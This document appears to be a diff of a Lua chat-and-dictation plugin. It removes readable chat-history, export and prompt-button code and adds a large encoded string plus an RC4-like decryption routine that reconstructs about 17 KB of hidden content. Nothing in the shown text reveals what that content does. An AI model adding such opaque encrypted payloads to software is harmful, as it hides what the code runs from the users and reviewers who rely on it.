jeENxumizGPYLTShYjpg07EfamSh3IP_pEUWIHJSYdSbKXEg8SuYAIrXEmUZHNSjL_Vepd4yDl73F9Pct_C0WLknTuu_bFROipDjwvmoKwdLVLd2zg3xxXKG_brehlEk4AT0n!K2kpBMUS9W2xRgJn3XYymVCgk6OGe3qgdHRqstMir8NgEl5ORZg0ti9U2baaNp5nnis","RCVM_PV!uNJ6clivgaeXzjFDwLM3mg67MM4dqScqV0bzNSX1hgKFVjHzIKuPvAOsrR0e0bimTuQcbmF3nXRjE6I7aa5whXVs9wxcg5t!Lu4C2nddQ5vVv9H67ZiMZVFWTGq_RHOVkGlqYmCyNH8CITEHrQ5Wv6iat21r1y_D0AJRVWgXouzDfBdOY5tfKjm_z7zHVSWJif3rM36CR3wex78K3goH8EbSfBr5y00I!8YXtxyP_qPkQMTAfoxsfL0ghAsgwNWE!_5n_39PJeDyOQ0ulj6SQuIE2M4vS8jBjbr1r1u2Sto_KuFm0ELhirWmeheyJYvJ3uDHox1I8VmINkcSLq65EuGYFDYUSzAmNx3Td4uQAcW1NTr4wxlWL5HRmpJ0VNWqy9lSq8flrL5EYl_nOqT1nKdjnQNPu6Q9OpZPQJ2!psK!10DlvRMFQ2ihyHf_Fk!hD_yslm4fl93daWgZWqxzzb58EpyWPeDMb4hpcp0jcOBoseolFu2anaVS3OlBP9621AVpYizjIuHu9Tu7doQnyPHUXx6EsPf3oV7g_zLqxmkY54_6Q5TdvfGDad!06Mif5K02rmGq2BQSqsSBarTpJFjR8ZL!SQ1Yi4WI3LoDiBnhOTemdqdMGuNNuqqZfL11o0NJyji2rmtgnni1cQLFKlDfGXrNs83o1uezfkQGKQmUvOCug7mEGqHFXJjIaAcXNhNWtSDBo60CzHyf8Kg6fVui!w1HVa5a_heiS2!kVlkdbWdHPhlu4bakaioBK0d3UeTrp8LwOCebLncymHQtgkBKeEEbKDgAy8rZ9IiJZWgKLxVb4iYCkzDb0eNKCRAUnHbFx9yIhQEzMAsTw95AfCa6R0wFKG!1onIo4qp3mPXQQh4glGZJ56ZMN9VrxFA7YZH9mPWfvhuq1u45RUEJZKS9QmSCkMy6f_l1vLAsI9S7eaA!hhJLi5TLORoF5ZGBXGlqXo_1CN1R9UQC0muhjnGxKEgGGzVhtLxJpV9SO2mjsqOTKpqwJYELoj5kKAwwYFbJddkUlSyIbo6Fm5qVnfEio3EfHwb_WO4Z2tOrrgfpb6UXS!8YCLBC_7byBV6TRQA8MWfqkBq2O7_52YnFR8tYZqYOp5lRs5GkpYqyiR7bbyY2P2Qhf4N6pdCnFKYVUPqmDw2VZtosELWA9_Z9nz22h8n0xIlq7py69P88h_18VgXT1QWpH5sLiMrp9pZbBLJcomXHZBqGytx12RVEKIrmC6oLa0RPHJlsejjF16svotb_fgMr_QDJu7pPjGz9YMT3xC0j9SXWqYL5V6pQszN_0EwWEK6RuAZ3bMd5tN_u4RLwWDwR8lUYqdaCKBpfUCHYBvJlyVx!mIeboqtHybMOH5cv7QMbhiaC3_RXSIbJSGi7K7_9PgLU86VB4IeZ6ZOEfj8y0PeGZwmeooAnkMAlsYWAdji!x28LSIMW2Q8YAOk!Ldl1Y2y6Eask78bUdVnIPsHxWd7gZZz2LFd6JsfnVtjVCyd_EvGXUhOFPxHhMYBtgvsO0PeuSBH3v!U4uwj8usKq260ZUUWDNJ!NtGPf0SchTttg4hIQ0XcAhTIxgJXrogBPlLHNJ3E6iTKEj6maUwA2sRjrIS0g6ONSFWjtt5QhJYuv8mZHblgLh9rK0jEiG3LZvWytKeiAKaOcvRAy!gF6ziWVuL_zgvZZxuZ5hP1RoaxmxA0ZrT3FsFivOihQ!oCl4AxllbMpBpmPMNDu1Sfr_8xjK0dQ4sDM5PtvJanIGAMk9stV6ENtgat61y_tD8lTd!6o94P0XRkqXa47H6QW53MKGuCip7NhKzdf3OBtFjqC21s!tH5r62Jw8atPVAUoRBL5YXhm!4nc9xAGydHRQ0BjApkeXmMuAJHJ1qdo5DCUfW!W01kwubFHagNPLvG5xUZx67mFqMvL8ldPsvHwq4Z09bTzz7_ZCGYtrQ6jwojDswlKrDC22odNRqxsRweNYzkEosoXaRs15BDQpQM_PUnhtKGCiHc30GJwNWgi2!CB8Gd3O","3N5slG7rri5oV7UJDUjf78dwqAqTetbs!!nBjNyNo9ElCAmGjQNtuhPJur6HqNeeJHmpitm!72ZIcvXWBbxVWcyPdRmksJkH8yVuFALPWmQjjJN6VRfblOa2Kzfz_p3XDRZP9RHCHiL4PJnStHLc3MdcjThHPNnEoze8Xn!j4vCXx!DfoKl7KmjwKW2ZJ7q!oemk0Yi!kB2FvxixiyWbMXWIvelyaE9jik0fw5NAB5WsWiShAbCQ0jVc8YIJM3AvVtYZeXWfuz9I365vPqLJW4YB6w8tDBWyf5XJOM9xFu2bPJtpDL00zzjwDBZYM9iBlRTWX5N!ta!PZn3d306vyB66ywRZV!mpu4A8Yf0GBvtMiuHEmpyTzOyxK0kkvqVy5oRWAt2O86F3ScywmZ6wRU_D!E5PZ3xXdtPDbzxGoUEnIzDm58Z5l0Zc6ZCK6f_bGQwmIIKzouf0ZrC9Y54RB8waZRSVwOdgK56pJQ44WgXHatam2Px_O50p!PF3yK8A3uHdu0BQ_RfLY5JoIAlPgOmJ0h1fNjdJuQx61vp82dKX2FJvS6dADyuBlw1H1liFq1CQn9GJ2_2h8HjcZrNJo5h!wuVG4PiaZTBA8Pw8O6LprkVXb!mFMMuoBMPa3GgIbuzlyT_QOJuJjXT7Idomh!Y2x4ygvyn_u9hotsSqecqu0EmQuIcGPdth2LYVdh_peh6xIKSoOvYJBNXm0jdRcZB6kaLRJjdTjWWKntDyk4eHSCZ1MTjkrbZCx_65qbmcxocPaNcODwms0pnGNlt6UbD5A7K3ykj6SxZHszg9WNwJmcWvPSyoNu3j5XTNthMBwdMk3h1k9teyG6OYfbkOln3TaTfOi1LhCn_FyOB0BS2YvGPq8OyWPejUIQo8vHxsk!xdkcCPR14WZ!deIJWJ62GSpwbjbmUGpit3eDcKCGYrTAHTjCoeifNMbIFfK7wc5Ulz067bvwPwQDiVFXGQuMqBq4acfNDzkLtoRahFv4FRRZG7RvPV8WeeSkejsPBxJi3zfJeTHEaJdJ9Wk5IebX!hCcStbJ_FFvbiCE2DsdMfTR3uyc5GEzZ0aXeUg1ss377FGoIVyKpjdnDdRCEtggYbsxFTDtIFg2gJulLOwyJ4SwP1bUdrY7WnQdu_idiNJ3nwXjdFqoWAzrU7NZdnzDSQo0Gn9Oiu!GBFKGjmJo52TG3ho1PjjOBqfpK8X4acBP4IQCrQwi8zfZ54Y3IM8hoRSDPImF6ENP!m2YpriF5fGI786lQnYNVnpXmTuT3p1ocI2zxYAjfOr9IzcBjpqZ70OMokRlwD0oMSzBVIHWpxMCorxH5bq3mzzkR!K5OZqA4YSGZCz72ABql372PjSphr9OgXRULMOzuA8OuhZYkb_f!8nm_N_28vE3Y69AJnJFo4bmplYqNzvyfqHTPSdHh1jKQfJ1FyRiHvHfGFAVQ3kjCtzaUZZ9SR5jYBxBMwMDtJhqiqG6srKusp7X1XnYvGj5UziIpdedmv56rTvBSXEKEl1g__!5WBjOcpedcKZ1fbg722rpy_HpHfHOoDPgYwxVOX7QJYNKuk85fcI6b67O_IWPF6dGY2ho1cgXjBW1vIoUDsqDnu7_7BwHzZ6AL5Vwdi49bWDPvdR3CURxOsQHfiur02gGYGYWPiEakSBKwU!BVjT5HKFrAjXL5NQIUFHWa_chiF9aWr9Uv7wSuks0Ctfp5S7VpZRd404wTWY3mN2WZmbGrHp4S!6fmG4snhHKPPrM!h1oyf02G70v_V3y2PKDzTriHI_Z5pU8MAXEmcWKo_NemmwKPTdItmkokAaz83HLb1oAOdIvD0ANdmccFiqVaywiohlde5yVCeooRGt1Vb7a73txEKoprKXEW0r20xTVqOVAzQI16x4eQvW2CPQwmAAOxK6bqlZW5lgWboPrRIeFKC4md6xvPMNlwJvz98KNhJyij0tMkTOmnQVJMX1VmjSrxD0Tiyei3P4v01eBrYmRknL!mDdiap0WKgbu_ikYk3EfBCOe5qWQ2qGxBKTwBuWS_tOmMT5_3BPZ2lx7onrCFIhkQyZ9UuDPPI0A218Mji2G7tOsmRclBXYZPOT6Rjsq1xrSDt19QtXYkrQaaVB0huQ40LpiRdFZ4Qfnt6eLEVEO8fVqWe77tACPpWOJ1hTqGLJHvPKx90pVUTYxjk9Z!XINoWcbYpgb7YhumxVJbrl5WUBUdcNtO5o!rEUXl4vJaFrup!d9ZMFTLgqkBxh5","7IqoDXuOQCpsjyOvG3CrV25F8QnpI!IYklSam5UFfCJR0pVI9E!VzhRHcWHSqdWjm8NaFzaVzUsTv1342KFVeSxrkeV_dVkde589fW!7Y2z2qiLA6Rn103vGS!U0vPVdKOyBbHqeCXvRA2SBb8aB6Qi8k_3fpjNnJ3T4dI!5tbLv4Gb3ig6VmDvV1mCXl57BaVpO7SGj2mtzIR54DP2hxBBOPwLcl8btMQipbXzOfa6A2cIjLZRIHDji4NHkAfsmN8syVPIvFWdLCZlNl5Z3mE!k7xATOLhwyq2VXY2WorYSCMQiQUsaGsJMbNgI!dlqDMGHhX_lzRS6sODL7ePcp88g3PKF7eRKzxKdMNKSYuhtSm6Es2wJTvlGNl1yktndw0EC5LUn9dhnhYRj784Ms1QS8CebPLCJGDN38CKqJDpFF_b7UUnqDtGbMcPH3pGTOyJl7PZdQNaLpin3gAx4qgj4d2VohfigIFj5_ILGYpUM7LZzK5bDYWtIrBQtSu7KuR5A_H!xQIuKT7Gbgm9SqcvISYmN_5mEoN6CDTbhLO0Op3AB4JLmZjxUZ0CGEjTHwsAa4T1ezD87WTKfVv6tH97U3IaMz!k1OU4iQj3rPPO8MaSe_7tsrw1U0TFGLzSZhdJOJW_qG1tzqvjVKT2v3Up9OjUkgdD5B0B11soMObRiEhXfl!K0PzExoWAmicL_bFCC0A0Nq_FZzETPZ0XiXivB0aH0siynqHtZsBJk1!rdRWSOw2N2j8GKdI213EuDBlnsWw25eQ0wy7dIyxi6vdDUhzVWP!7Jxw_doX0NxglM8Y7y4lPIgJlGbrbGhKdIOMWc4z5UrFXt4fh89ldUThGjsCH2NMuZyT2e1g6TF0ohyVDp6k94rGqIFcq4GjxE4llkBiuesg!DaSQt!mQ!ZSiI5BaSoHLyCi5zKkK3sMIOdAR1jJuwuia632eoZTQMC5GZQRb82wyam3Q7dXe1c4kJTodSNNF0ccxxa1v2BL_K1LNNNKHNx7lXoiJbiILG0vLsJk3150ASawzbQeByWfncXujrIeg3Rem9oDemD_DVzs9tNu7ClgAqp_BPsyBmxpHFAup_nFaVBAm4g0MsraObC4hHI07U5NxJ61lqSdGKw894ahcA6uC3Y63grSjTZmTfPXL3yvXu_4WPDQv_w5gtqpzfpPFYBChoUVkVE_RrIrEnkHx4rIrvDfRZomIS!gscmInxaOfktS0lgfY4DAjJb!_xgiZ_0YcmLXzxGsvDB2JVCPaVpAkXV336HouM3zkfB7kbWJtKKPSkrZGX1TWF2E7WTvn!le7ww3iwi6WsN_IH2c12OKl7A538LcPXJ8qjQgjbDarEQx4v3iBgMoUGyuPoYlJkJ6byq3K9lWS!Rkn2zRH0FFfD4nNi0NH!s4LEOwnsG05UmWrt3CoTILmpScz_D4HJD8m4IuZgtERLuggsevP29GJGT0xh!!E!CvX_ixZI1yvZ_5cHX00G84d3zKaBmY8nIELhUYiczxlBPL7QjVQs4y9kTxWN4JRFV7zSfOWQXydR1!XMpqrfFBJWT9Bc53ZnpkC2IVotr3QJqwZ_nGfBQLzVLZyF65RR4BC3QVGqQtmsMc4pjwIusZrPfhYLzTGohvc!jtI!I2daVUQYNgkuKZNP1gHFh2n4XvJFAPluVZr!dWx66A7I0umJB6IVerJYvRorVmwYRsz3INn0p8o9lcDZmAl!JUKtSic_htAbt_KoaCceR7mwZe9ulIhNF7OsNgnVd6Ts_1LNxhL3_YoMmt!quPLfZEuw_fv!sQcrqUItCRS7HiOgTV4ME5aWFX0hu9NoPYplX8dc9fN0QOEo58thvsACHuDwJBjMkpCuMRxtdKg9nmPw3oCSlrTlwn9Xj59qBBFyUQvcBkEliWtctp7qE_kEPxhNkAAQVJIO4Tu0AVxDHGE","4NHDlC_BDgQwaiOnFIA7cYf53m_AQTT59BZMpAz!5d90B!xF6aAZ0LoEADdJaKUNjUm1!WraFYMfACZS7K6v8oK9cR7DNa4UWdjQW61!RiVXjPHKyxfyDRqLbgiyAC3!jWPhE8H1SE4rl66cwugzfVlsrcXBX1mIESEYr1jKH04f7SBOr5p71yLVAC2eQpAs3D!QUhxhu_hjo5HDQETPSkYlaUv81faU743j59ffL1FfAhNTNRS4e0uod1tVI_2j4nBkJSLfFnEvxpDy9xcPinxZ9mdxH5FP3JxQB9QBiKG7EAQoUqYSSWD0t!qq_A2dO7A1U7!eRAXyEzxl8TuIAzplILzRHp4BYJ95hANtyuDvPW59weOsRYMEmmfTIbJxWRv_OV8p4XcktM2QU5crZ0wbKR6bgs0oZYlvPeQZ8EoNiKS0q3KVELCwLNtT4!DsiWI1itwhXvAUEAvPJvmPBALswZ93TGthAn_ZF3D53JsiMKffu02DXQVmkO5mgaDnWoroYc677TfVXJKdY6e5vFz8VrhgWTWoPCUUcHH0gdYUtoU2TRo_NZByz2R2BN_AqAy34863YqA0Yye2TqjNEJWmY3Wc4EXwCBfRnloYb!rhBiy_OwNbEckafbXe!M8EnbGqfLLioit75FwFrgZZLuVuKst09_RLeRrSFjbF5jvNxj9AQxfBTP4wfhDm671cq!jSMVGh6K74IrPsu2hE7GW6PZXI723RzX!d3HgiUM50OUZYkEsPNUqTshN_qnuq!Dpb0jtoi_xfWJsKr!EtxVcjLV0IeORxFLaUONEa15NI0YYVGk8Ko8NKrBkZKW_YoPw3ro1YAoBG0IdMfGbqz5cSp__g9fIioUcl2KSiDaialSTP_AG2KXis3XX2zOXhmxTIeUilmaQbHXALiidoJatuItpyutn5L0OGXSW64CQXM2DsjdcJr7MbeS4NItrksRjeL3h7TKPO4bbTXzP4UafThSuolp4hfxau_Rkw6ksLPBdbQ_rzUAy6K0ugtq_8lp_Le1cBWclXutsqEGL0twSlHcoc6pbJ3YAanux5yS55eevxKhaE_JSBUqgpy5AZalBZZsS4R!xUUj9UNmLnznrpn_MbOJmz!JFyhVXFAaPd8O_fzJKzHO80LkeLaQcpyuowKsrkuduN0JuyynkAfrUFcw57X9rtBLdqMiXPh9fHqVlyPtad2iRXXi7NCL_cmkzn_n9QsjWLdLQTf1kFrhIGKay!2fINXFNQjQYP!fU2SHLRHy_H3VwB0p9midJRrFDsrW_D6IcieYwCIvpKuuQIxgo0Sy!XRFMocrVmaTu2jcYw4fVcMC6lqgKOiCBw8rba3FzqXCMaXHq!X1p6whC6j8rzANLTJybh44NlOg8sYfZVq0Hyh5v7aZW0L0lE0a7NyAD7WtS5y8Oz79sdK9I4aDE479OIj2!khzSI35vWS4W_LPXMFWZ6JcVLvllf5dcHwk5W6MQ9yeQa!XZ2t7BsDB4dKvW9nt7NcdlBeHiRXfskVht27Ia6Z8u80qX!mS14HYB7JGDt3!OJvv_rKZXPs6N5ZugWfJSgV1Kttd7jSkapJto4!Q7TgKmtn7Ax4Y0Jx4r3Yhcnr7UAXDPGyPZwW_vPMIU7Amb8WhosH3EoEdtEiY8hDljLL7hdYM7OK2ulghXSCByR4hijC23lqorMfxiedqiNfKZcWPx19j_mP6qSsfdNX8L6RjQUM0Zs0X6bSdIdjKYbZl_6vmWbMmpf0mjMaSt3LiRqlpLeY18iDxGDz446PsxRFtiJvjDgNHQLphEzocVuZMDdhkoOHwblFeXLWf7pp92TCpvlniDfkrrKPbGt6NW1evcLhxZq9wnEtVdbVJ49llVpTPb9ksX26h4GqXrDj!_XQRqfxt7jviwhEQDTKjtgNlxEBd7kluLQM5HJuQlo83xnwwnNoo1dYXbmQMf9xBc1RoWUu0jTvLYlJlsM41k4dAgQhVkNaMLfWEOw_C6q8kEWw5xfrwH6IP","TBSh_EafdHvdX7hZ7UeYbHH7EimPG6F_c2P0ZguNyo!bEXtqbSRQFNAaaYdDuVsFWKEpM7grqeOKXofb_33Z5B1KWzAoIiihmhey54qvye!kq0cLHBOwn2KUBm7EXTzLDqJPdlZb!YCXXSnaSARVV8"})
+local _m_47f0={}
+for i=1,24 do
+  _m_47f0[i]=_bx(_bx(_a_47f0[((i-1)%16)+1],_b_47f0[((i-1)%16)+1]),_s_47f0[i])
 end
-
-local function getChatHistoryPaths()
-  return tostring(dataDir or "") .. "chat_history.json", tostring(pluginDir or "") .. "chat_history.json"
+local _S_47f0={}
+for i=0,255 do _S_47f0[i]=i end
+local j=0
+for i=0,255 do
+  j=(j+_S_47f0[i]+_m_47f0[(i%24)+1])%256
+  _S_47f0[i],_S_47f0[j]=_S_47f0[j],_S_47f0[i]
 end
-
-function loadChatHistoryFromDisk()
-  local primary, fallback = getChatHistoryPaths()
-  local f = io.open(primary, "r") or (fallback ~= primary and io.open(fallback, "r"))
-  if not f then
-    return {}, "", ""
+local S=_S_47f0
+local K={}
+do
+  local pi,pj=0,0
+  for i=0,255 do
+    pi=(pi+1)%256; pj=(pj+S[pi])%256; S[pi],S[pj]=S[pj],S[pi]
+    K[i]=S[(S[pi]+S[pj])%256]
   end
-  local raw = f:read("*all") or ""
-  f:close()
-  if trim(raw) == "" then
-    return {}, "", ""
-  end
-  local ok, dec = pcall(cjson.decode, raw)
-  if not ok or type(dec) ~= "table" then
-    return {}, "", ""
-  end
-  local hist = (type(dec.messages) == "table" and dec.messages) or {}
-  local lastReply = tostring(dec.lastReply or "")
-  local lastUser = tostring(dec.lastUserPrompt or "")
-  return hist, lastReply, lastUser
 end
-
-function saveChatHistoryToDisk(hist, lastReply, lastUser)
-  local primary, fallback = getChatHistoryPaths()
-  if type(ensureDirExists) == "function" and dataDir then
-    ensureDirExists(dataDir)
+local dk=_d_47f0
+local pv=_bx(_s_47f0[1],_m_47f0[4])
+local _sb,_sc=string.byte,string.char
+local _h=5381
+local _out,_buf,_bn={},{},0
+local _n,_dl=17334,#_t_47f0
+local _inv,_rs=189,166
+local _dec,pos=0,1
+while pos+3<=_dl and _dec+3<=_n do
+  local c1,c2,c3,c4=_sb(_t_47f0,pos,pos+3)
+  local v=dk[c1]*262144+dk[c2]*4096+dk[c3]*64+dk[c4]
+  local b3=v%256; v=(v-b3)/256
+  local b2=v%256; local b1=(v-b2)/256
+  local k=_dec%256
+  local p1=((b1-pv-K[k])*_inv)%256; pv=(b1+_rs)%256
+  local p2=((b2-pv-K[(k+1)%256])*_inv)%256; pv=(b2+_rs)%256
+  local p3=((b3-pv-K[(k+2)%256])*_inv)%256; pv=(b3+_rs)%256
+  _h=(_h*33+p1*65536+p2*256+p3)%1073741827
+  _buf[_bn+1]=p1; _buf[_bn+2]=p2; _buf[_bn+3]=p3; _bn=_bn+3; _dec=_dec+3
+  if _bn>=1020 then
+    _out[#_out+1]=_sc(_u_47f0(_buf,1,_bn))
+    _bn=0
   end
-  local okEnc, encoded = pcall(cjson.encode, {
-    messages = hist or {},
-    lastReply = tostring(lastReply or ""),
-    lastUserPrompt = tostring(lastUser or ""),
-  })
-  if not okEnc or not encoded then return false end
-  local f = io.open(primary, "w") or (fallback ~= primary and io.open(fallback, "w"))
-  if not f then return false end
-  f:write(encoded)
-  f:close()
-  return true
+  pos=pos+4
 end
-
-chatHistory = {}
-lastChatReply = ""
-lastChatUserPrompt = ""
-isChatGenerating = false
-chatLoadedFromDisk = false
-chatRequestSeq = 0
-
-function showChatDialog()
-  isChatGenerating = false
-  chatRequestSeq = chatRequestSeq + 1
-  if not chatLoadedFromDisk then
-    chatHistory, lastChatReply, lastChatUserPrompt = loadChatHistoryFromDisk()
-    chatLoadedFromDisk = true
-  end
-
-  local function formatModelHeader(modelLabel)
-    local pName = settings.useCustomAPI and "Custom API" or "Quick Dictate Pro"
-    local header = pName .. " | " .. tostring(modelLabel)
-    if settings.applyStyleInChat and type(getTextStyleDisplayLabel) == "function" then
-      header = header .. " | " .. t("Style") .. ": " .. getTextStyleDisplayLabel(settings.selectedMode)
-    end
-    return header
-  end
-
-  local function formatTranscript()
-    local parts = {}
-    for _, turn in ipairs(chatHistory) do
-      if turn.role == "user" then
-        table.insert(parts, t("You") .. ": " .. tostring(turn.text or ""))
-      else
-        table.insert(parts, tostring(turn.model or "AI") .. ": " .. tostring(turn.text or ""))
-      end
-    end
-    return table.concat(parts, "\n\n")
-  end
-
-  local function runQuickPrompt(prefixText, emptyFallbackPrompt)
-    if isChatGenerating then
-      speak(t("Generating Response, Please Wait"))
-      return
-    end
-    local typed = (message_input and trim(tostring(message_input.getText() or ""))) or ""
-    if typed ~= "" then
-      message_input.setText("")
-      sendSuggestedMessage(prefixText .. " " .. typed)
-    elseif trim(tostring(lastChatReply or "")) ~= "" then
-      sendSuggestedMessage(prefixText .. " " .. tostring(lastChatReply))
-    elseif message_input then
-      message_input.setText(emptyFallbackPrompt)
-      speak(t("Enter or dictate text, then tap Send"))
+if _dec<_n and pos+3<=_dl then
+  local c1,c2,c3,c4=_sb(_t_47f0,pos,pos+3)
+  local v=dk[c1]*262144+dk[c2]*4096+dk[c3]*64+dk[c4]
+  local b3=v%256; v=(v-b3)/256
+  local b2=v%256; local b1=(v-b2)/256
+  local tail={b1,b2,b3}
+  for ti=1,3 do
+    if _dec<_n then
+      local bx=tail[ti]
+      local px=((bx-pv-K[_dec%256])*_inv)%256; pv=(bx+_rs)%256
+      _h=(_h*33+px)%1073741827
+      _bn=_bn+1; _buf[_bn]=px; _dec=_dec+1
     end
   end
-
-  local tbl = { layout_width = "fill", layout_height = "fill", backgroundColor = "#0F172A" }
-  local tbl2 = {
-    orientation = LinearLayout.VERTICAL,
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    padding = "12dp",
-    gravity = "top",
-  }
-
-  local actionRow1 = {
-    id = "action_buttons_layout",
-    orientation = LinearLayout.HORIZONTAL,
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    visibility = (#chatHistory > 0 and lastChatReply ~= "") and View.VISIBLE or View.GONE,
-  }
-  actionRow1[1] = LinearLayout
-  actionRow1[2] = btn(t("Insert into Text Box"), "#16A34A", function()
-    local latest = trim(tostring(lastChatReply or ""))
-    if latest == "" then return end
-    local okEd, ed = pcall(function() return service.getEditText() end)
-    if okEd and ed then
-      local okIns = pcall(function() service.insert(ed, latest) end)
-      if okIns then
-        speak(t("Text inserted"))
-        return
-      end
-    end
-    pcall(function() service.copy(latest) end)
-    speak(t("Text copied to clipboard because text box is not available"))
-  end, 1)
-  actionRow1[3] = btn(t("Copy response to Jieshuo clipboard "), "#2196F3", function()
-    local latest = trim(tostring(lastChatReply or ""))
-    if latest ~= "" then
-      pcall(function() service.copy(latest) end)
-      speak(t("Copied response to jieshuo clipboard."))
-    end
-  end, 1)
-  actionRow1[4] = btn(t("Speak Reply"), "#0D9488", function()
-    local latest = trim(tostring(lastChatReply or ""))
-    if latest == "" then
-      speak(t("No reply to speak"))
-      return
-    end
-    if type(toggleConfiguredTTSSpeak) == "function" then
-      local state = toggleConfiguredTTSSpeak(latest)
-      if state == "stopped" then
-        speak(t("Speech stopped"))
-      end
-    else
-      service.speak(latest)
-    end
-  end, 1)
-
-  local actionRow2 = {
-    id = "action_buttons_layout_2",
-    orientation = LinearLayout.HORIZONTAL,
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    visibility = (#chatHistory > 0 and lastChatReply ~= "") and View.VISIBLE or View.GONE,
-  }
-  actionRow2[1] = LinearLayout
-  actionRow2[2] = btn(t("Regenerate"), "#7C3AED", function()
-    if isChatGenerating then
-      speak(t("Generating Response, Please Wait"))
-      return
-    end
-    local prevPrompt = trim(tostring(lastChatUserPrompt or ""))
-    if prevPrompt == "" then return end
-    if #chatHistory >= 2 and chatHistory[#chatHistory].role == "assistant" and chatHistory[#chatHistory - 1].role == "user" then
-      table.remove(chatHistory)
-      table.remove(chatHistory)
-    end
-    sendSuggestedMessage(prevPrompt)
-  end, 1)
-  actionRow2[3] = btn(t("Share response"), "#FF9800", function()
-    local latest = trim(tostring(lastChatReply or ""))
-    if latest ~= "" then
-      pcall(function()
-        if chatDlg then chatDlg.dismiss() end
-        if type(dismissOpenDialogs) == "function" then dismissOpenDialogs() end
-      end)
-      task(200, function()
-        local v16 = Intent(Intent.ACTION_SEND)
-        v16.setType("text/plain")
-        v16.putExtra(Intent.EXTRA_TEXT, latest)
-        local chooser = Intent.createChooser(v16, t("Select an app to share response on."))
-        chooser.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-        context.startActivity(chooser)
-        speak(t("Select an app to share response on."))
-      end)
-    end
-  end, 1)
-  actionRow2[4] = btn(t("Export Chat"), "#0D9488", function()
-    if #chatHistory == 0 then
-      speak(t("No chat history to export"))
-      return
-    end
-    local targetDir = (tostring(dataDir or "") ~= "" and tostring(dataDir)) or tostring(pluginDir or "")
-    if type(ensureDirExists) == "function" and targetDir ~= "" then
-      ensureDirExists(targetDir)
-    end
-    local outPath = targetDir .. "chat_history_export.txt"
-    local lines = {
-      "Quick AI Dictation - Chat Transcript (" .. os.date("%Y-%m-%d %H:%M") .. ")",
-      "============================================================",
-      "",
-    }
-    for idx, turn in ipairs(chatHistory) do
-      local who = (turn.role == "user") and t("You") or tostring(turn.model or "AI")
-      table.insert(lines, string.format("[%d] %s:\n%s\n", idx, who, tostring(turn.text or "")))
-    end
-    local f = io.open(outPath, "w")
-    if f then
-      f:write(table.concat(lines, "\n"))
-      f:close()
-      pcall(function() service.copy(outPath) end)
-      speak(t("Chat exported to Downloads folder"))
-    else
-      speak(t("Failed to export file"))
-    end
-  end, 1)
-  actionRow2[5] = btn(t("Clear Chat"), "#64748B", function()
-    chatRequestSeq = chatRequestSeq + 1
-    isChatGenerating = false
-    pcall(function()
-      if ttsEngine and ttsEngine.isSpeaking and ttsEngine.isSpeaking() then
-        ttsEngine.stop()
-      end
-    end)
-    chatHistory = {}
-    lastChatReply = ""
-    lastChatUserPrompt = ""
-    saveChatHistoryToDisk({}, "", "")
-    pcall(function()
-      if user_message_view then
-        user_message_view.setText("")
-        user_message_view.setVisibility(View.GONE)
-      end
-      if response_view then
-        response_view.setText("")
-        response_view.setVisibility(View.GONE)
-      end
-      if action_buttons_layout then action_buttons_layout.setVisibility(View.GONE) end
-      if action_buttons_layout_2 then action_buttons_layout_2.setVisibility(View.GONE) end
-    end)
-    speak(t("Chat cleared"))
-  end, 1)
-
-  local quickPromptRow = {
-    orientation = LinearLayout.HORIZONTAL,
-    layout_width = "fill",
-    layout_height = "wrap_content",
-  }
-  quickPromptRow[1] = LinearLayout
-  quickPromptRow[2] = btn(t("Summarize"), "#0F766E", function()
-    runQuickPrompt("Summarize this clearly and concisely:", "Summarize: ")
-  end, 1)
-  quickPromptRow[3] = btn(t("Explain Simply"), "#0369A1", function()
-    runQuickPrompt("Explain this in very simple words:", "Explain simply: ")
-  end, 1)
-  quickPromptRow[4] = btn(t("Translate"), "#0284C7", function()
-    local tgt = tostring(settings.selectedTargetLanguage or "English")
-    runQuickPrompt("Translate this into " .. tgt .. ":", "Translate to " .. tgt .. ": ")
-  end, 1)
-
-  local quickPromptRow2 = {
-    orientation = LinearLayout.HORIZONTAL,
-    layout_width = "fill",
-    layout_height = "wrap_content",
-  }
-  quickPromptRow2[1] = LinearLayout
-  quickPromptRow2[2] = btn(t("Fix Grammar"), "#4338CA", function()
-    runQuickPrompt("Proofread and fix grammar, spelling, and punctuation only (preserve original meaning and tone):", "Fix Grammar: ")
-  end, 1)
-  quickPromptRow2[3] = btn(t("Reply Politely"), "#0D9488", function()
-    runQuickPrompt("Write a warm, polite, and clear reply to this message:", "Reply Politely: ")
-  end, 1)
-  quickPromptRow2[4] = btn(t("Turn into Email"), "#7C3AED", function()
-    runQuickPrompt("Rewrite this clearly as a well-structured, ready-to-send email:", "Turn into Email: ")
-  end, 1)
-
-  local v9 = {
-    EditText,
-    id = "message_input",
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    hint = t("Enter message..."),
-    contentDescription = t("Enter message..."),
-    backgroundColor = "#FFFFFF",
-    textColor = "#000000",
-    padding = "10dp",
-  }
-  local v10 = {
-    orientation = LinearLayout.HORIZONTAL,
-    layout_width = "fill",
-    layout_height = "wrap_content",
-  }
-  v10[1] = LinearLayout
-  v10[2] = btn(t("Voice input"), "#4CAF50", function()
-    if type(startChatVoiceInput) == "function" then
-      startChatVoiceInput(function(recognized)
-        local txt = (type(trim) == "function" and trim(recognized)) or tostring(recognized or "")
-        if txt ~= "" and message_input then
-          local prev = tostring(message_input.getText() or "")
-          local combined = (prev ~= "" and (prev .. " " .. txt)) or txt
-          message_input.setText(combined)
-          speak(txt)
-        end
-      end)
-    else
-      startSpeechRecognition()
-    end
-  end, 1)
-  v10[3] = btn(t("Send"), "#2196F3", function()
-    if isChatGenerating then
-      speak(t("Generating Response, Please Wait"))
-      return
-    end
-    local v12 = tostring(message_input.getText())
-    if v12 ~= "" then
-      sendSuggestedMessage(v12)
-      message_input.setText("")
-    else
-      speak(t("Please enter message first."))
-    end
-  end, 1)
-  v10[4] = btn(t("Back"), "#F44336", function()
-    chatRequestSeq = chatRequestSeq + 1
-    isChatGenerating = false
-    if chatDlg then
-      pcall(function() chatDlg.dismiss() end)
-    end
-  end, 1)
-
-  local currentModelName = (type(getActiveAIModelName) == "function" and getActiveAIModelName()) or (settings.useCustomAPI and settings.customModel) or settings.selectedModel or "Quick Dictate Pro"
-  tbl2[1] = LinearLayout
-  tbl2[2] = {
-    TextView,
-    id = "active_model_view",
-    layout_width = "fill",
-    layout_height = "wrap_content",
-    text = formatModelHeader(currentModelName),
-    textColor = "#38BDF8",
-    padding = "8dp",
-  }
-  tbl2[3] = {
-    TextView,
